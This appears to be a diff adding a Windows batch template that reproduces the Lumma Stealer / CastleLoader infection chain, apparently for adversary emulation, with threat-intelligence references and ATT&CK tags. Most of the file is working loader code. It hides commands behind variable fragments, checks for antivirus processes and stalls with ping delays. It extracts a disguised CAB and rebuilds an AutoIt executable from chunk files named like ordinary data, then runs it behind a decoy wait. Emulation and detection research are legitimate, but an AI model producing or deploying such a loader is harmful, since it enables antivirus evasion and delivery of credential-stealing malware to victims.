@@ -1,0 +1,80 @@
+:: This template will be obfuscated as part of the cmake workflow
+:: References:
+::  https://www.netskope.com/blog/beyond-signatures-detecting-lumma-stealer-with-an-ml-powered-sandbox
+::  https://unit42.paloaltonetworks.com/preventing-clickfix-attack-vector/
+::  https://www.bitdefender.com/en-us/blog/labs/lummastealer-second-life-castleloader
+::  https://www.forcepoint.com/blog/x-labs/unmasking-lumma-stealer-campaign
+::  https://www.joesandbox.com/analysis/1599251/0/html
+::  https://www.genians.co.kr/en/blog/threat_intelligence/lumma-infostealer
+
+echo off 
+set QvigFmBAolRaOhsKNSHW=
+set KaOnBF=250
+set TASKWORD=task
+set LISTWORD=list
+set FINDWORD=find
+set STRWORD=str
+set FORWARDSLASHVAR=/
+set BACKSLASHVAR=\
+set IFLAGVAR=%FORWARDSLASHVAR%I
+set PINGWORD=ping
+set NSWITCHVAR=-n
+set PINGCOUNT=203
+set LOCALHOSTVAR=127.0.0.1
+set STARTCOMMAND=start
+set WAITWORD=wait
+set WAITFLAG=%FORWARDSLASHVAR%%WAITWORD%
+set EXTRACTWORD=extrac
+set EXTRACTCOMMAND=%EXTRACTWORD%32
+set YFLAGVAR=%FORWARDSLASHVAR%Y
+set EFLAGVAR=%FORWARDSLASHVAR%E
+set PSTEXTVAR=.pst
+set PLANEWORD=plane
+set MKDIRCOMMAND=md
+set DOUBLEDOTVAR=..
+set CHDIRCOMMAND=cd
+set LLETTERVAR=L
+set COMEXTVAR=.com
+set PARENTDIRVAR=%DOUBLEDOTVAR%%BACKSLASHVAR%
+set IMAGESWORD=images
+set CHOICECOMMAND=choice
+set DFLAGVAR=%FORWARDSLASHVAR%d
+set TFLAGVAR=%FORWARDSLASHVAR%t
+set COPYFLAGS=%FORWARDSLASHVAR%b %FORWARDSLASHVAR%y
+set COPYCOMMAND=copy
+set VFLAGVAR=%FORWARDSLASHVAR%V
+
+:: T1518.001 security software discovery
+:: T1678 delay script execution using pings
+:: tasklist | findstr /I "wrsa opssvc" & ping -n 203 127.0.0.1
+%TASKWORD%%LISTWORD% | %FINDWORD%%STRWORD% %IFLAGVAR% "wrsa opssvc" & %PINGWORD% %NSWITCHVAR% %PINGCOUNT% %LOCALHOSTVAR%
+set /a concerts=38190769
+:: tasklist | findstr "AvastUI SophosHealth ekrn bdservicehost nsWscSvc AVGUI"
+%TASKWORD%%LISTWORD% | %FINDWORD%%STRWORD% "AvastUI SophosHealth ekrn bdservicehost nsWscSvc AVGUI"
+
+:: create directory for autoit components
+%MKDIRCOMMAND% %concerts%
+
+:: T1140 decompress cab file and rebuild autoit components from chunks
+:: start /wait extrac32 /Y /E plane.pst *.*
+:: set /p ="MZ" > %concerts%\images.com <nul
+:: findstr /V "Tx" Pepper >> %concerts%\images.com
+:: copy /b /y %concerts%\images.com + Knitting + Financial + Exposed + Medicine + Gain + Action + Capture + Falange + Tooling %concerts%\images.com
+:: cd %concerts%
+:: copy /b /y ..\Creates.pst + ..\Jogging.pst + ..\March.pst + ..\Oregano.pst + ..\Cheese.pst + ..\Binder.pst + ..\Polo.pst L
+%STARTCOMMAND% %WAITFLAG% %EXTRACTCOMMAND% %YFLAGVAR% %EFLAGVAR% %PLANEWORD%%PSTEXTVAR% *.*
+set /p ="MZ" > %concerts%%BACKSLASHVAR%%IMAGESWORD%%COMEXTVAR% <nul
+%FINDWORD%%STRWORD% %VFLAGVAR% "Tx" Pepper >> %concerts%%BACKSLASHVAR%%IMAGESWORD%%COMEXTVAR%
+%COPYCOMMAND% %COPYFLAGS% %concerts%%BACKSLASHVAR%%IMAGESWORD%%COMEXTVAR% + Knitting + Financial + Exposed + Medicine + Gain + Action + Capture + Falange + Tooling %concerts%%BACKSLASHVAR%%IMAGESWORD%%COMEXTVAR%
+%CHDIRCOMMAND% %concerts%
+%COPYCOMMAND% %COPYFLAGS% %PARENTDIRVAR%Creates%PSTEXTVAR% + %PARENTDIRVAR%Jogging%PSTEXTVAR% + %PARENTDIRVAR%March%PSTEXTVAR% + %PARENTDIRVAR%Oregano%PSTEXTVAR% + %PARENTDIRVAR%Cheese%PSTEXTVAR% + %PARENTDIRVAR%Binder%PSTEXTVAR% + %PARENTDIRVAR%Polo%PSTEXTVAR% %LLETTERVAR%
+
+:: Execute autoit script
+:: start start images.com L
+:: cd ..
+%STARTCOMMAND% %IMAGESWORD%%COMEXTVAR% %LLETTERVAR%
+%CHDIRCOMMAND% %DOUBLEDOTVAR%
+
+:: Decoy delay to keep the batch script running while the autoit script continues
+:: choice /d y /t %KaOnBF%
+%CHOICECOMMAND% %DFLAGVAR% y %TFLAGVAR% %KaOnBF%
